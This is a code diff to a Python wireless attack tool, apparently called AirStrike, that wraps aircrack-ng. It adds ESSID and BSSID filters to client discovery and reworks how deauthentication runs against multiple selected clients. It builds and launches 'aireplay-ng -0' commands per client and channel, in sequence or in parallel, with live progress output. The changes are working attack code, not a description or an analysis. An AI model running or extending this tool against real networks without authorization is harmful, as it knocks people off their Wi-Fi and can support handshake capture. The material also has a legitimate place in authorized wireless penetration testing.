@@ -279,7 +279,7 @@ class AirStrikeApp:
             while self._running_refresh:
                 networks, _ = self.network_scanner.refresh()
                 self.network_table.update_networks(networks)
-                time.sleep(1.0)  # matches airodump-ng --write-interval 1
+                time.sleep(0.5)  # matches airodump-ng --write-interval 1 (refresh more frequently)
         
         import threading
         self._refresh_thread = threading.Thread(target=refresh_loop, daemon=True)
@@ -964,12 +964,13 @@ class AirStrikeApp:
     def _stop_host_live_scan(self) -> None:
         """Stop host live scan and airodump process (idempotent)."""
         self._host_refresh_running = False
-        if hasattr(self, '_host_refresh_thread'):
+        if hasattr(self, '_host_refresh_thread') and self._host_refresh_thread is not None:
             self._host_refresh_thread.join(timeout=2.0)
         self.host_table.stop_live()
         self.network_scanner.stop_scan()
 
-    def run_global_host_discovery(self, write_output: Optional[Path] = None, channel: Optional[int] = None) -> bool:
+    def run_global_host_discovery(self, write_output: Optional[Path] = None, channel: Optional[int] = None,
+                                 essid_filter: Optional[str] = None, bssid_filter: Optional[str] = None) -> bool:
         """Run global host/client discovery across all networks/channels."""
         print_section_header(self.console, "WIRELESS HOST DISCOVERY", f"Interface: {self.monitor_interface}")
 
@@ -993,6 +994,69 @@ class AirStrikeApp:
             self.prompts.show_error(f"Failed to start scan: {e}")
             return False
 
+        # Validate filters against initial scan data
+        # Wait for airodump-ng to populate CSV and find matching networks
+        import time
+        initial_networks = []
+        initial_clients = []
+        matching_bssids = set()
+        filter_error = None
+
+        # Retry up to 10 times with 1 second delay to allow airodump-ng to capture the specific network
+        # This is important because the card might be hopping channels
+        max_attempts = 10 if (essid_filter or bssid_filter) else 3
+        for attempt in range(max_attempts):
+            initial_networks, initial_clients = self.network_scanner.refresh()
+            
+            matching_bssids = set()
+            if essid_filter:
+                for net in initial_networks:
+                    if net.essid == essid_filter:
+                        matching_bssids.add(net.bssid)
+            elif bssid_filter:
+                for net in initial_networks:
+                    if net.bssid == bssid_filter:
+                        matching_bssids.add(net.bssid)
+                        break
+            
+            # If we found matches, or if we aren't filtering and found any networks, we're good
+            if ( (essid_filter or bssid_filter) and matching_bssids ) or ( not essid_filter and not bssid_filter and initial_networks ):
+                break
+                
+            # Faster sleep (0.5s) since write-interval is now 1s
+            # If we have some data but not filtered target, wait less time
+            if initial_networks:
+                time.sleep(0.5)
+            else:
+                time.sleep(1.0)
+
+        if essid_filter and not matching_bssids:
+            filter_error = f"No access point found with ESSID: {essid_filter}"
+        elif bssid_filter and not matching_bssids:
+            filter_error = f"No access point found with BSSID: {bssid_filter}"
+
+        if filter_error:
+            self._stop_host_live_scan()
+            self.prompts.show_error(filter_error)
+            return False
+
+        # If filters provided, set filter context in host table
+        if essid_filter or bssid_filter:
+            matching_aps = len(matching_bssids)
+            # Count initial clients matching the filter
+            matching_clients = [c for c in initial_clients if c.bssid in matching_bssids]
+            self.host_table.set_filter_context(
+                essid=essid_filter,
+                bssid=bssid_filter,
+                matching_aps=matching_aps,
+                total_clients=len(matching_clients)
+            )
+            # Update with filtered initial data so first display is correct
+            self.host_table.update_data(matching_clients, initial_networks)
+        else:
+            # No filters - update with all data
+            self.host_table.update_data(initial_clients, initial_networks)
+
         # Start live display
         self.host_table.start_live(refresh_rate=2.0)
 
@@ -1001,8 +1065,32 @@ class AirStrikeApp:
         def host_refresh_loop():
             while self._host_refresh_running:
                 networks, clients = self.network_scanner.refresh()
-                self.host_table.update_data(clients, networks)
-                time.sleep(1.0)  # matches airodump-ng --write-interval 1
+                # Apply filtering if specified
+                if essid_filter or bssid_filter:
+                    # Build BSSID set from networks matching filter
+                    filter_bssids = set()
+                    if essid_filter:
+                        for net in networks:
+                            if net.essid == essid_filter:
+                                filter_bssids.add(net.bssid)
+                    elif bssid_filter:
+                        for net in networks:
+                            if net.bssid == bssid_filter:
+                                filter_bssids.add(net.bssid)
+                                break
+                    # Filter clients by matching BSSIDs
+                    filtered_clients = [c for c in clients if c.bssid in filter_bssids]
+                    # Update filter context with current counts
+                    self.host_table.set_filter_context(
+                        essid=essid_filter,
+                        bssid=bssid_filter,
+                        matching_aps=len(filter_bssids),
+                        total_clients=len(filtered_clients)
+                    )
+                    self.host_table.update_data(filtered_clients, networks)
+                else:
+                    self.host_table.update_data(clients, networks)
+                time.sleep(0.5)  # matches airodump-ng --write-interval 1 (refresh more frequently)
         
         import threading
         self._host_refresh_thread = threading.Thread(target=host_refresh_loop, daemon=True)
@@ -1018,7 +1106,31 @@ class AirStrikeApp:
                 # Refresh data only while scan is active (background thread handles updates)
                 if scan_active:
                     networks, clients = self.network_scanner.refresh()
-                    self.host_table.update_data(clients, networks)
+                    # Apply filtering if specified
+                    if essid_filter or bssid_filter:
+                        # Build BSSID set from networks matching filter
+                        filter_bssids = set()
+                        if essid_filter:
+                            for net in networks:
+                                if net.essid == essid_filter:
+                                    filter_bssids.add(net.bssid)
+                        elif bssid_filter:
+                            for net in networks:
+                                if net.bssid == bssid_filter:
+                                    filter_bssids.add(net.bssid)
+                                    break
+                        # Filter clients by matching BSSIDs
+                        filtered_clients = [c for c in clients if c.bssid in filter_bssids]
+                        # Update filter context with current counts
+                        self.host_table.set_filter_context(
+                            essid=essid_filter,
+                            bssid=bssid_filter,
+                            matching_aps=len(filter_bssids),
+                            total_clients=len(filtered_clients)
+                        )
+                        self.host_table.update_data(filtered_clients, networks)
+                    else:
+                        self.host_table.update_data(clients, networks)
                 
                 try:
                     choice = self.prompts.get_input("", default="")
@@ -1092,6 +1204,17 @@ class AirStrikeApp:
             self.prompts.show_error("No valid hosts selected")
             return
         
+        # Build BSSID -> channel mapping from host_table networks
+        bssid_to_channel = {}
+        for net in self.host_table.networks:
+            bssid_to_channel[net.bssid.upper()] = net.channel
+        
+        # Build target list: (client_mac, bssid, count, channel)
+        targets = []
+        for client, count in selected_clients:
+            channel = bssid_to_channel.get(client.bssid.upper(), 0)
+            targets.append((client.station_mac, client.bssid, count, channel))
+        
         # Prompt for sync vs async execution
         self.console.print()
         self.console.print("[bold]Multi-target deauth execution mode:[/bold]")
@@ -1105,95 +1228,158 @@ class AirStrikeApp:
         
         async_mode = choice != "1"
         
-        if async_mode:
-            self._run_async_deauth(selected_clients)
-        else:
-            self._run_sync_deauth(selected_clients)
-
-    def _run_sync_deauth(self, targets: List[tuple]) -> None:
-        """Run synchronous (sequential) deauth on multiple targets."""
-        for client, count in targets:
-            self.console.print(f"\n[cyan]Deauthenticating {client.station_mac} from {client.bssid} ({count} packets)...[/cyan]")
-            # Use the existing deauth logic
-            self._run_single_deauth(client.station_mac, client.bssid, count)
-
-    def _run_async_deauth(self, targets: List[tuple]) -> None:
-        """Run asynchronous (parallel) deauth on multiple targets with live status."""
-        import threading
-        from rich.live import Live
-        from rich.table import Table
-        from rich.text import Text
+        if not self.prompts.confirm_action("Proceed with deauthentication attack?"):
+            self.prompts.show_info("Attack cancelled")
+            return
         
-        results = {}
+        if async_mode:
+            self._run_deauth_async_hosts(targets)
+        else:
+            self._run_deauth_sync_hosts(targets)
+
+    def _build_deauth_args_hosts(self, client_mac: str, bssid: str, count: int) -> list:
+        """Build the aireplay-ng command for one client (host discovery flow).
+        
+        Uses stdbuf -o0 for unbuffered output when available so
+        packet-sending progress is visible in real time.
+        """
+        args = [
+            "aireplay-ng",
+            "-0", str(count),  # deauth count
+            "-a", bssid,
+            "-c", client_mac,
+            self.monitor_interface
+        ]
+        if shutil.which("stdbuf"):
+            return ["stdbuf", "-o0"] + args
+        return args
+
+    def _run_deauth_sync_hosts(self, targets) -> None:
+        """Run deauth attacks sequentially, streaming aireplay-ng output live."""
+        import subprocess
+        import time
+        
+        for client_mac, bssid, count, channel in targets:
+            self.prompts.show_info(f"Launching deauth attack on {client_mac} ({count} packets)...")
+            
+            # Set channel before deauth
+            if channel > 0:
+                self._set_channel(channel)
+            
+            args = self._build_deauth_args_hosts(client_mac, bssid, count)
+            
+            try:
+                # Run aireplay-ng and stream output
+                process = subprocess.Popen(
+                    args,
+                    stdout=subprocess.PIPE,
+                    stderr=subprocess.STDOUT,
+                    bufsize=0  # unbuffered
+                )
+                
+                returncode, _ = self._stream_deauth_output(process)
+                
+                if returncode == 0:
+                    self.prompts.show_success(f"Deauth attack on {client_mac} completed")
+                else:
+                    self.prompts.show_error(f"Deauth attack on {client_mac} failed (exit code: {returncode})")
+                    
+            except FileNotFoundError:
+                self.prompts.show_error("aireplay-ng not found. Install aircrack-ng package.")
+                break
+            except KeyboardInterrupt:
+                self.console.print("\n[yellow]Attack interrupted by user[/yellow]")
+                # Ensure the process is terminated
+                try:
+                    process.terminate()
+                    process.wait(timeout=2)
+                except Exception:
+                    pass
+                break
+            except Exception as e:
+                self.prompts.show_error(f"Error running aireplay-ng: {e}")
+                break
+            
+            # Small delay between multiple targets
+            time.sleep(1)
+
+    def _run_deauth_async_hosts(self, targets) -> None:
+        """Run deauth attacks on all clients simultaneously (parallel processes).
+        
+        A live status panel shows the latest aireplay-ng progress update for
+        every client at once ("Sending 64 directed DeAuth ... [x|y ACKs]"),
+        the same status previously shown per-client in sequential mode.
+        """
+        import subprocess
+        import threading
+        
+        results = {}  # client_mac -> dict(returncode, lines)
         results_lock = threading.Lock()
+        statuses = {client_mac: "starting..." for client_mac, _, _, _ in targets}
+        statuses_lock = threading.Lock()
         processes = []
         
-        # Start all aireplay-ng processes
-        for client, count in targets:
-            args = [
-                "stdbuf", "-o0",
-                "aireplay-ng",
-                "--deauth", str(count),
-                "-a", client.bssid,
-                "-c", client.station_mac,
-                self.monitor_interface
-            ]
-            
-            # Use process_manager for tracking
-            managed = self.process_manager.start_process(
-                name=f"deauth_{client.station_mac.replace(':', '')}",
-                args=args,
-                stdout_callback=None,
-                stderr_callback=None,
-            )
-            processes.append((client, managed, count))
-        
-        # Live status display
-        class StatusPanel:
-            def __rich_console__(self, console, options):
-                table = Table(title="ASYNC DEAUTH STATUS", border_style="red", show_header=True)
-                table.add_column("HOST MAC", style="green", width=17)
-                table.add_column("BSSID", style="blue", width=17)
-                table.add_column("TARGET PKTS", style="cyan", width=12, justify="right")
-                table.add_column("STATUS", style="white", width=30)
-                table.add_column("OUTPUT", style="dim", overflow="ellipsis")
-                
-                with results_lock:
-                    for client, proc, count in processes:
-                        mac = client.station_mac
-                        result = results.get(mac, {"returncode": None, "lines": []})
-                        status = "Running" if result["returncode"] is None else ("Success" if result["returncode"] == 0 else "Failed")
-                        status_style = "yellow" if result["returncode"] is None else ("green" if result["returncode"] == 0 else "red")
-                        last_line = result["lines"][-1] if result["lines"] else "Starting..."
-                        table.add_row(mac, client.bssid, str(count), Text(status, style=status_style), last_line)
-                
-                yield table
-        
-        def drain_output(client, process):
-            lines = []
+        # Launch all aireplay-ng processes first
+        for client_mac, bssid, count, channel in targets:
+            self.prompts.show_info(f"Launching deauth attack on {client_mac} ({count} packets)...")
             try:
-                for line in iter(process.process.stdout.readline, ''):
-                    if not line:
-                        break
-                    line = line.rstrip()
-                    lines.append(line)
-                    with results_lock:
-                        results[client.station_mac] = {"returncode": None, "lines": lines}
-                process.process.wait()
+                # Set channel before deauth
+                if channel > 0:
+                    self._set_channel(channel)
+                
+                process = subprocess.Popen(
+                    self._build_deauth_args_hosts(client_mac, bssid, count),
+                    stdout=subprocess.PIPE,
+                    stderr=subprocess.STDOUT,
+                    bufsize=0
+                )
+                processes.append((client_mac, process, channel))
+            except FileNotFoundError:
+                self.prompts.show_error("aireplay-ng not found. Install aircrack-ng package.")
+                # Clean up any already-launched processes before returning
+                for _, proc, _ in processes:
+                    proc.terminate()
+                return
+            except Exception as e:
+                self.prompts.show_error(f"Error launching aireplay-ng for {client_mac}: {e}")
+        
+        def render_status_panel():
+            text = Text()
+            with statuses_lock:
+                for client_mac, _, channel in targets:
+                    status = statuses.get(client_mac, "")
+                    text.append(f"  {client_mac} (ch {channel})  ", style="cyan")
+                    text.append(f"{status}\n", style="dim white")
+            return text
+
+        class _StatusPanel:
+            """Dynamic renderable: rebuilds the panel on every refresh tick."""
+            def __rich_console__(self, console, options):
+                yield render_status_panel()
+
+        def _drain(client_mac: str, proc, channel) -> None:
+            def on_progress(message: str) -> None:
+                with statuses_lock:
+                    statuses[client_mac] = message
+
+            try:
+                returncode, lines = self._stream_deauth_output(
+                    proc, stream=False, on_progress=on_progress
+                )
                 with results_lock:
-                    results[client.station_mac] = {"returncode": process.process.returncode, "lines": lines}
+                    results[client_mac] = {"returncode": returncode, "lines": lines}
             except Exception as e:
                 with results_lock:
-                    results[client.station_mac] = {"returncode": -1, "lines": [f"Error: {e}"]}
-        
+                    results[client_mac] = {"returncode": -1, "lines": [f"Error: {e}"]}
+
         threads = []
-        for client, process, count in processes:
-            t = threading.Thread(target=drain_output, args=(client, process), daemon=True)
+        for client_mac, process, channel in processes:
+            t = threading.Thread(target=_drain, args=(client_mac, process, channel), daemon=True)
             t.start()
             threads.append(t)
-        
+
         live = Live(
-            StatusPanel(),
+            _StatusPanel(),
             console=self.console,
             refresh_per_second=4,
             auto_refresh=True,
@@ -1202,83 +1388,49 @@ class AirStrikeApp:
             live.start()
             for t in threads:
                 t.join()
+        except KeyboardInterrupt:
+            # User pressed Ctrl+C - terminate all processes
+            self.console.print("\n[yellow]Attack interrupted by user[/yellow]")
+            for _, proc, _ in processes:
+                try:
+                    proc.terminate()
+                except Exception:
+                    pass
+            # Wait for threads to finish
+            for t in threads:
+                t.join(timeout=2)
         finally:
             live.stop()
         
         # Report results
         self.console.print()
-        for client, _, count in targets:
-            result = results.get(client.station_mac, {"returncode": -1, "lines": []})
+        for client_mac, _, _, _ in targets:
+            result = results.get(client_mac, {"returncode": -1, "lines": []})
             if result["returncode"] == 0:
-                self.prompts.show_success(f"{client.station_mac}: Sent {count} deauth packets")
+                self.prompts.show_success(f"{client_mac}: Deauth attack completed")
             else:
-                self.prompts.show_error(f"{client.station_mac}: Failed (exit code {result['returncode']})")
-                for line in result["lines"][-5:]:
+                self.prompts.show_error(f"{client_mac}: Failed (exit code {result['returncode']})")
+                for line in result.get("lines", [])[-5:]:
                     self.console.print(f"  [dim]{line}[/dim]")
 
-    def _run_single_deauth(self, client_mac: str, bssid: str, count: int) -> None:
-        """Run single deauth attack."""
-        args = [
-            "stdbuf", "-o0",
-            "aireplay-ng",
-            "--deauth", str(count),
-            "-a", bssid,
-            "-c", client_mac,
-            self.monitor_interface
-        ]
-        
-        self.console.print(f"[dim]Running: {' '.join(args)}[/dim]")
-        returncode, lines = self._run_capture_output(args)
-        
-        if returncode == 0:
-            self.prompts.show_success(f"Sent {count} deauth packets to {client_mac}")
-        else:
-            self.prompts.show_error(f"Deauth failed (exit code {returncode})")
-            for line in lines[-10:]:
-                self.console.print(f"  [dim]{line}[/dim]")
-
-    def _run_capture_output(self, args: List[str], stream: bool = False, on_progress: callable = None) -> tuple:
-        """Run command and capture output."""
+    def _set_channel(self, channel: int) -> bool:
+        """Set the monitor interface to the specified channel."""
         import subprocess
-        
-        process = subprocess.Popen(
-            args,
-            stdout=subprocess.PIPE,
-            stderr=subprocess.STDOUT,
-            text=True,
-            bufsize=1,
-        )
-        
-        lines = []
-        buffer = bytearray()
-        
-        def process_output():
-            nonlocal buffer, lines
-            if on_progress and buffer:
-                try:
-                    on_progress(buffer.decode(errors="replace"))
-                except Exception:
-                    pass
-            if buffer:
-                lines.append(buffer.decode(errors="replace").strip())
-                buffer = bytearray()
-            return lines
-        
         try:
-            while True:
-                ch = process.stdout.read(1)
-                if ch == '' and process.poll() is not None:
-                    break
-                if ch:
-                    if ch == '\n':
-                        process_output()
-                    else:
-                        buffer += ch.encode()
-        finally:
-            process_output()
-            process.wait()
-        
-        return process.returncode, lines
+            result = subprocess.run(
+                ["iw", "dev", self.monitor_interface, "set", "channel", str(channel)],
+                capture_output=True,
+                timeout=5
+            )
+            if result.returncode == 0:
+                self.console.print(f"[dim]Set channel to {channel}[/dim]")
+                return True
+            else:
+                self.prompts.show_warning(f"Failed to set channel {channel}: {result.stderr.decode().strip()}")
+                return False
+        except Exception as e:
+            self.prompts.show_warning(f"Error setting channel {channel}: {e}")
+            return False
 
     def cleanup(self) -> None:
         """Cleanup resources."""
@@ -1401,6 +1553,18 @@ Examples:
         metavar="FILE",
         help="Write scan results to CSV file (default: no persistent output)"
     )
+    # Filtering arguments (mutually exclusive)
+    filter_group = listhosts_parser.add_mutually_exclusive_group()
+    filter_group.add_argument(
+        "--essid", "-e",
+        metavar="ESSID",
+        help="Filter hosts by access point ESSID (exact match)"
+    )
+    filter_group.add_argument(
+        "--bssid", "-b",
+        metavar="BSSID",
+        help="Filter hosts by access point BSSID (exact match, case-insensitive)"
+    )
     
     return parser
 
@@ -1485,11 +1649,24 @@ def cmd_listwifi(args) -> int:
 
 def cmd_listhosts(args) -> int:
     """List wireless hosts/clients command (global discovery)."""
+    from airstrike.core.validation import validate_mac_address
+    
     app = AirStrikeApp()
     app.kill_conflicts = args.kill
     
     if not app.initialize():
         return 1
+    
+    # Validate and normalize BSSID if provided
+    bssid_filter = None
+    if getattr(args, 'bssid', None):
+        try:
+            bssid_filter = validate_mac_address(args.bssid)
+        except ValueError as e:
+            app.prompts.show_error(str(e))
+            return 1
+    
+    essid_filter = getattr(args, 'essid', None)
     
     try:
         # Detect interfaces
@@ -1522,8 +1699,13 @@ def cmd_listhosts(args) -> int:
         # Parse channel if specified
         channel = args.channel if hasattr(args, 'channel') and args.channel else None
         
-        # Run global host discovery
-        if not app.run_global_host_discovery(write_output=write_output, channel=channel):
+        # Run global host discovery with filters
+        if not app.run_global_host_discovery(
+            write_output=write_output, 
+            channel=channel,
+            essid_filter=essid_filter,
+            bssid_filter=bssid_filter
+        ):
             return 1
         
         return 0
